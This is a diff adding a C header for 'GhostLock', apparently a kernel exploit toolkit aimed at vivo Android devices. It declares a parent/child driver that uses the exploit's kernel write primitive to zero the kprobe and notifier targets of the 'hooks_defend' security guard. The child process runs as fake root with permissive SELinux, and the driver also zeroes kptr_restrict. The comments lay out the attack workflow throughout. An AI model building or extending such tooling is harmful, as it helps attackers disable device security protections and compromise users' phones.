@@ -1,0 +1,64 @@
+/* GhostLock — shared vivo hooks_defend neutralisation driver.
+ *
+ * Route-neutral orchestration around the guard planner in hooks_defend.c:
+ * the rooted child checks the auto gate, discovers the guard's kprobe/notifier
+ * targets through BTF+BPF, and sends them over st_fd/go_fd; the parent (which
+ * owns the exploit's write primitive) executes each zero write through
+ * struct kernel_write_primitive and acknowledges.  The child verifies every
+ * target by BPF readback and retries nonzero ones up to three rounds.
+ */
+#ifndef GHOSTLOCK_GUARD_DRIVER_H
+#define GHOSTLOCK_GUARD_DRIVER_H
+
+#include <stddef.h>
+#include <stdint.h>
+
+#include "guard/hooks_defend.h"
+#include "support/kernel_write.h"
+
+#ifdef __cplusplus
+extern "C" {
+#endif
+
+/* Log sink: one line per call, without a trailing newline.  NULL discards. */
+typedef void (*guard_driver_log_fn)(void *opaque, const char *line);
+
+struct guard_driver_child_config {
+    const char *module_name;   /* struct module name, normally "hooks_defend" */
+    unsigned options;          /* HD_OPT_* */
+    int auto_mode;             /* recheck bsp_security attrs; SKIP if unarmed */
+    guard_driver_log_fn log;
+    void *log_opaque;
+};
+
+struct guard_driver_parent_config {
+    /* Link-time VA of kernel.symbols.kptr_restrict; 0 = absent.  The parent
+     * writes (kptr_restrict + slide) zero when the child reports NEED_KPTR. */
+    uint64_t kptr_restrict;
+    uint64_t slide;
+    /* 1 when kptr_restrict is already the exact runtime target (a direct-map
+     * alias, as GhostLock's attack_write needs); 0 adds slide to a link-time VA
+     * (the timer's stage_write path). */
+    int kptr_direct;
+    guard_driver_log_fn log;
+    void *log_opaque;
+};
+
+/* Child side (fake-root, full caps, permissive SELinux).  Discovers the
+ * targets, drives the parent's zero writes and verifies the readback.  Returns
+ * 0 on neutralised or auto-skipped, -1 on failure. */
+int guard_driver_child_run(int st_fd, int go_fd,
+                           const struct guard_driver_child_config *cfg);
+
+/* Parent side (owner of the write primitive).  Handles SKIP, NEED_KPTR,
+ * PLAN/RETRY and DONE messages; every write goes through prim->write_zero.
+ * Returns 0 on a clean DONE or SKIP, -1 otherwise. */
+int guard_driver_parent_run(int st_fd, int go_fd,
+                            const struct guard_driver_parent_config *cfg,
+                            const struct kernel_write_primitive *prim);
+
+#ifdef __cplusplus
+}
+#endif
+
+#endif
